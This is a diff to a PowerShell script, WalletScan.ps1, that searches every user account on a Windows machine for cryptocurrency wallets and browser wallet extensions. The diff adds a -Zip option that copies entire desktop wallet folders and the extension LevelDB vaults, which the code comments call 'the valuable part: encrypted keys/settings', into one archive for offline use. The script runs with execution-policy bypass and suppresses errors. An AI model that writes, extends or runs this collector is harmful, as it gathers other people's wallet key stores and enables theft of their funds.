@@ -8,6 +8,12 @@ Usage:
   powershell -ExecutionPolicy Bypass -File .\WalletScan.ps1
   powershell -ExecutionPolicy Bypass -File .\WalletScan.ps1 -AllUsers
   powershell -ExecutionPolicy Bypass -File .\WalletScan.ps1 -AllUsers -Out "$env:TEMP\report.txt"
+  powershell -ExecutionPolicy Bypass -File .\WalletScan.ps1 -AllUsers -Out "$env:TEMP\report.txt" -Zip "$env:TEMP\found.zip"
+
+  -Zip : additionally PACKS everything found into one zip file:
+         every detected DESKTOP WALLET folder (copied whole),
+         every detected WALLET EXTENSION LevelDB vault (Local Extension Settings\<id>).
+         The scan report itself is included inside the zip as _REPORT.txt.
 
 Output style: SUMMARY ONLY.
   - Users WITH findings get a compact block (wallets / extensions / broker domains).
@@ -16,7 +22,8 @@ Output style: SUMMARY ONLY.
 #>
 param(
     [switch]$AllUsers,
-    [string]$Out = ""
+    [string]$Out = "",
+    [string]$Zip = ""
 )
 
 $ErrorActionPreference = 'SilentlyContinue'
@@ -57,6 +64,21 @@ $script:report = New-Object System.Collections.Generic.List[string]
 function Out($text, $fg) {
     $script:report.Add($text)
     if ($fg) { Write-Host $text -ForegroundColor $fg } else { Write-Host $text }
+}
+
+# ---------- Collect-to-zip infrastructure ----------
+$script:collectPaths = New-Object System.Collections.Generic.List[object]
+function Add-Collect($user, $label, $path) {
+    if (-not (Test-Path -LiteralPath $path)) { return }
+    $safeUser = ($user     -replace '[^A-Za-z0-9_.-]', '_')
+    $safeLbl  = ($label    -replace '[^A-Za-z0-9_.-]', '_')
+    $entry = "$safeUser -- $safeLbl"
+    $n = 2
+    while ($script:collectPaths | Where-Object { $_.Entry -eq $entry }) {
+        $entry = "$safeUser -- $safeLbl ($n)"; $n++
+    }
+    $script:collectPaths.Add([pscustomobject]@{ Entry = $entry; Path = $path })
+    Prog ("    [collect] {0}" -f $entry) DarkGray
 }
 
 # Name => critical path relative to AppData\Roaming
@@ -160,6 +182,8 @@ foreach ($T in $targets) {
         $r.Walls.Add(("{0}  ({1} files, {2} MB, last:{3})  key: {4}  @ {5}" -f `
             ('{0,-17}' -f $w.Key), $files.Count, $sizeMB, $lastStr, ($keyFiles -join ', '), $path))
         $script:cntWalletHits++
+
+        if ($Zip) { Add-Collect $T.Name $w.Key $path }
     }
 
     # ---------- [2] Browser wallet extensions ----------
@@ -183,8 +207,13 @@ foreach ($T in $targets) {
                     $j = Get-Content $extJson -Raw -Encoding UTF8 | ConvertFrom-Json
                     foreach ($add in $j.addons) {
                         if ($add.defaultLocale.name -imatch $walletKeywords) {
-                            $r.Exts.Add(("{0}  v{1}  @ Firefox/{2}" -f ('{0,-22}' -f '"' + $add.defaultLocale.name + '"'), '', $prof.Name))
+                            $r.Exts.Add(("{0}  @ Firefox/{1}  id={2}" -f ('{0,-40}' -f '"' + $add.defaultLocale.name + '"'), $prof.Name, $add.id))
                             $script:cntExtHits++
+                            if ($Zip -and $add.path) {
+                                # Firefox keeps extension storage under the profile; pack the extension's own folder when present
+                                $fxDir = Split-Path -Parent $add.path
+                                Add-Collect ("$($T.Name)_FX$($prof.Name)") ($add.defaultLocale.name) $fxDir
+                            }
                         }
                     }
                 } catch {}
@@ -208,6 +237,12 @@ foreach ($T in $targets) {
                     $r.Exts.Add(("""{0}"" v{1}  @ {2}/{3}  id={4}  vault={5}" -f `
                         $n, $ver.Name, $br.Short, $prof.Name, $id.Name, $(if($hasLes){'YES'}else{'NO'})))
                     $script:cntExtHits++
+                    # Pack the extension VAULT (the valuable part: encrypted keys/settings in LevelDB)
+                    if ($Zip -and $hasLes) {
+                        Add-Collect ("$($T.Name)_$($br.Short)_$($prof.Name)") ($n) $les
+                        # Also pack the extension program folder itself (manifest/JS versions may matter offline)
+                        Add-Collect ("$($T.Name)_$($br.Short)_$($prof.Name)") ("ext-code_" + $n) $ver.FullName
+                    }
                 }
             }
         }
@@ -302,7 +337,7 @@ if ($withFindings.Count -gt 0) {
         Out ""
         Out ("### USER: $($u.Name)") White
         if ($u.Walls.Count -gt 0) {
-            Out ("  DESKTOP WALLETS ({0}):" -f $u.Walls.Count) 
+            Out ("  DESKTOP WALLETS ({0}):" -f $u.Walls.Count)
             foreach ($l in $u.Walls) { Out ("    [+] $l") Green }
         }
         if ($u.Exts.Count -gt 0) {
@@ -318,7 +353,7 @@ if ($withFindings.Count -gt 0) {
         }
     }
 } else {
-    Out "" 
+    Out ""
     Out "  NO FINDINGS ON THIS MACHINE." Red
 }
 
@@ -331,6 +366,35 @@ Out $sep Cyan
 Out ("TOTALS  |  users: {0} scanned ({1} with findings)  |  desktop wallets: {2}  |  extensions: {3}  |  broker domains: {4}/{5}  |  elapsed: {6}s" -f `
     $targets.Count, $withFindings.Count, $script:cntWalletHits, $script:cntExtHits, $brokerHitsGlobal.Count, $brokerDomains.Count, $elapsedSec) Cyan
 Out $sep Cyan
+
+# ---------- Optional: pack everything found into one ZIP ----------
+if ($Zip) {
+    Prog "[*] packing collected items into zip ..." Yellow
+    $fullZip = if ([System.IO.Path]::IsPathRooted($Zip)) { $Zip } else { Join-Path $PWD.ProviderPath $Zip }
+    $zdir = Split-Path $fullZip -Parent
+    if ($zdir -and -not (Test-Path $zdir)) { New-Item -ItemType Directory -Path $zdir -Force | Out-Null }
+    if (Test-Path $fullZip) { Remove-Item $fullZip -Force }
+
+    if ($script:collectPaths.Count -gt 0) {
+        $stage = Join-Path ([System.IO.Path]::GetTempPath()) ("ws_collect_" + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $stage -Force | Out-Null
+        $okCount = 0
+        foreach ($c in $script:collectPaths) {
+            Copy-Item -LiteralPath $c.Path -Destination (Join-Path $stage $c.Entry) -Recurse -Force
+            if ($?) { $okCount++ }
+        }
+        # Include the scan report inside the zip too
+        [System.IO.File]::WriteAllLines((Join-Path $stage '_REPORT.txt'), $script:report, (New-Object System.Text.UTF8Encoding $true))
+        Compress-Archive -Path "$stage\*" -DestinationPath $fullZip -Force
+        Remove-Item $stage -Recurse -Force
+        $zipMB = [math]::Round((Get-Item $fullZip).Length / 1MB, 2)
+        Out ""
+        Out ("COLLECTED {0} item(s) -> {1}  ({2} MB)" -f $okCount, $fullZip, $zipMB) Green
+    } else {
+        Out ""
+        Out "NOTHING TO COLLECT - no wallet folders or vaults were found." DarkGray
+    }
+}
 
 # ---------- Save log ----------
 if ($Out) {
